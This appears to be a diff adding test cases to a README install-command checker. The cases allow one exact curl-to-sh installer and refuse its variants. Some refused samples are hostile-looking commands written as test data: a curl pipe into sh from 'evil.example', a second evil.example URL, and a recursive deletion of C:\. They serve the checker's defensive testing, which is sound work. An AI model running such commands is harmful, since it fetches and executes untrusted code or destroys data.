@@ -1192,6 +1192,11 @@ def readme_failures(readme_text):
     return len(readme_all), failures
 
 
+def _readme_fence(commands):
+    """A paragraph and one fence of `commands`, as a README states them."""
+    return 'Install it.\n\n```\n' + commands + '\n```\n\n'
+
+
 # A README read through `readme_failures`, the path `main` takes, so a check
 # that splits the fences but never reads the PowerShell ones is caught here and
 # not only by the cases above that call `undeclared_powershell` directly.
@@ -1200,6 +1205,54 @@ README_REGRESSION_CASES = [
      'Install it.\n\n```powershell\nRemove-Item -Recurse C:\\\n```\n', 1),
     ('a README PowerShell fence of the five cmdlets passes through main\'s path',
      'Install it.\n\n```powershell\nNew-Item -ItemType Directory -Force -Path x\n```\n', 0),
+    # The one-line installer (#2620, HW-DR-0077 amendment of 2026-12-25). The
+    # first case is the line the install page carries. Every other case is a
+    # neighbor of it, and each stays refused: the arm passes one pipeline of two
+    # pieces and no other pipe into a shell.
+    ('the one-line installer, exactly as the install page carries it, passes',
+     _readme_fence('curl -fsSL https://headwater.tools/install.sh | sh'), 0),
+    ('the same pipe from another host is refused, both pieces',
+     _readme_fence('curl -fsSL https://evil.example/install.sh | sh'), 2),
+    ('the install script over http is refused, both pieces',
+     _readme_fence('curl -fsSL http://headwater.tools/install.sh | sh'), 2),
+    ('another script of the same host piped into sh is refused, both pieces',
+     _readme_fence('curl -fsSL https://headwater.tools/install.bash | sh'), 2),
+    ('the install script piped into bash is refused, both pieces',
+     _readme_fence('curl -fsSL https://headwater.tools/install.sh | bash'), 2),
+    ('the install script piped into sudo sh is refused, both pieces',
+     _readme_fence('curl -fsSL https://headwater.tools/install.sh | sudo sh'), 2),
+    ('the install script piped into sh with arguments is refused, both pieces',
+     _readme_fence('curl -fsSL https://headwater.tools/install.sh | sh -s -- --anything'), 2),
+    ('a bare fetch of the install script is refused: it is not the release download',
+     _readme_fence('curl -fsSL https://headwater.tools/install.sh'), 1),
+    ('sh alone is refused',
+     _readme_fence('sh'), 1),
+    ('sh with a script operand is refused',
+     _readme_fence('sh install.sh'), 1),
+    ('the one-line installer with a third piece is refused, all three pieces',
+     _readme_fence('curl -fsSL https://headwater.tools/install.sh | sh | tee log'), 3),
+    ('the one-line installer behind a first piece is refused, its two pieces',
+     _readme_fence('printf x | curl -fsSL https://headwater.tools/install.sh | sh'), 2),
+    ('the install curl with -o is refused, both pieces',
+     _readme_fence('curl -fsSL -o x https://headwater.tools/install.sh | sh'), 2),
+    ('the install curl with a long option is refused, both pieces',
+     _readme_fence('curl -fsSL --insecure https://headwater.tools/install.sh | sh'), 2),
+    ('the install curl with other short options is refused, both pieces',
+     _readme_fence('curl -fsSLk https://headwater.tools/install.sh | sh'), 2),
+    ('the install curl with a second URL is refused, both pieces',
+     _readme_fence('curl -fsSL https://headwater.tools/install.sh https://evil.example/x | sh'), 2),
+    ('the one-line installer whose sh is redirected is refused, both pieces',
+     _readme_fence('curl -fsSL https://headwater.tools/install.sh | sh > log'), 2),
+    ('a command chained onto the one-line installer is refused, and the installer is not',
+     _readme_fence('curl -fsSL https://headwater.tools/install.sh | sh && npm install'), 1),
+    ('the one-line installer is not the release download, so cargo after it is refused',
+     _readme_fence('curl -fsSL https://headwater.tools/install.sh | sh')
+     + _readme_fence('cargo install --locked headwater-cli'), 1),
+    ('cargo after the release download still passes when the one-line installer leads',
+     _readme_fence('curl -fsSL https://headwater.tools/install.sh | sh')
+     + _readme_fence('curl -fsSLO https://github.com/headwater-ai/headwater/releases/download/'
+                     'v0.18.0/headwater-v0.18.0-x86_64-unknown-linux-musl.tar.gz')
+     + _readme_fence('cargo install --locked headwater-cli'), 0),
 ]
 
 
